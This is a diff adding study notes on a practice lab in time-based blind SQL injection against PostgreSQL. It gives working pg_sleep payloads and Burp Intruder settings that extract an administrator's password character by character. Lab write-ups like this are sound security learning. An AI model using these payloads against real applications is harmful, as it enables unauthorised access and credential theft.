@@ -246,3 +246,22 @@ SQL Injection is a vulnerability where an attacker can interfere with the querie
 *   Length: `'||(SELECT CASE WHEN (LENGTH(password)=20) THEN pg_sleep(10) ELSE pg_sleep(0) END FROM users WHERE username='administrator')||'`
 *   Characters: `'||(SELECT CASE WHEN (SUBSTR(password,§1§,1)='§a§') THEN pg_sleep(10) ELSE pg_sleep(0) END FROM users WHERE username='administrator')||'`
 *   *Note:* To extract the password, we would use Burp Intruder (Cluster Bomb) and filter the results by "Response Time" (looking for the 10-second delays).
+
+## 🧪 Lab 15: Blind SQL injection with time delays and information retrieval (Practitioner Level)
+**Concept:** Extracting data by causing deliberate time delays in the database response when a condition is true. This lab uses PostgreSQL.
+
+**1. Confirm Time Delay Vulnerability:**
+*   Payload: `'||(SELECT CASE WHEN (1=1) THEN pg_sleep(5) ELSE pg_sleep(0) END)||'`
+*   Result: The response was delayed by 5 seconds.
+
+**2. Determine Password Length:**
+*   Payload: `'||(SELECT CASE WHEN (LENGTH(password)=20) THEN pg_sleep(5) ELSE pg_sleep(0) END FROM users WHERE username='administrator')||'`
+*   Result: Delayed response confirmed the password length is 20.
+
+**3. Extract Password Character by Character:**
+*   Payload: `'||(SELECT CASE WHEN (SUBSTR(password,§1§,1)='§a§') THEN pg_sleep(5) ELSE pg_sleep(0) END FROM users WHERE username='administrator')||'`
+*   Used Burp Intruder (Cluster Bomb). Set Resource Pool to `Maximum concurrent requests = 1` to accurately measure response time.
+*   Result: Filtered by the highest `Response received` times (above 5000ms) to identify the correct character for each position. Logged in as `administrator`.
+
+**Key Takeaway:**
+*   Time-based Blind SQLi is heavily dependent on network conditions. If `pg_sleep(10)` causes confusion, `pg_sleep(5)` can be used. Always use `SingleThread` (concurrent=1) for accurate timing.
